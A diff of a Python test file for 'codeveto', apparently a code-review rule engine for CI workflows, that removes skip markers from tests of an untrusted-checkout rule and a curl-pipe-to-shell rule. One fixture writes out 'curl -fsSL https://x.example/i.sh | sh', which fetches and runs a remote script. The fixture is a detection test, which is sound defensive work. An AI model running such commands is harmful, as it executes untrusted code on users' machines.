@@ -8,11 +8,9 @@ from codeveto.embedded import Embedded
 from codeveto.engine import CoverageStatus, DefaultPolicy, EngineResult, review
 from codeveto.model import Changeset, FileChange
 from codeveto.rules import ci, load_rules
-from codeveto.rules.base import Hit
 
 REGISTRY = load_rules()
 WF = ".github/workflows/ci.yml"
-HAS_HIT_SEVERITY = "severity" in Hit.__dataclass_fields__
 
 
 def _review(*files: FileChange) -> EngineResult:
@@ -175,7 +173,6 @@ def test_untrusted_checkout_workflow_run_head() -> None:
     assert [f.severity for f in result.findings if f.rule == "ci/untrusted-checkout"] == ["error"]
 
 
-@pytest.mark.skipif(not HAS_HIT_SEVERITY, reason="engine without Hit.severity")
 def test_untrusted_checkout_data_only_is_a_warning() -> None:
     text = (
         "on: pull_request_target\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n"
@@ -190,7 +187,6 @@ def test_untrusted_checkout_data_only_is_a_warning() -> None:
     ]
 
 
-@pytest.mark.skipif(not HAS_HIT_SEVERITY, reason="engine without Hit.severity")
 def test_curl_pipe_shell_severity_follows_the_case() -> None:
     text = _steps("curl -fsSL https://x.example/i.sh | sh\ncurl -fsSL http://x.example/i.sh | sh")
     result = _added(text)
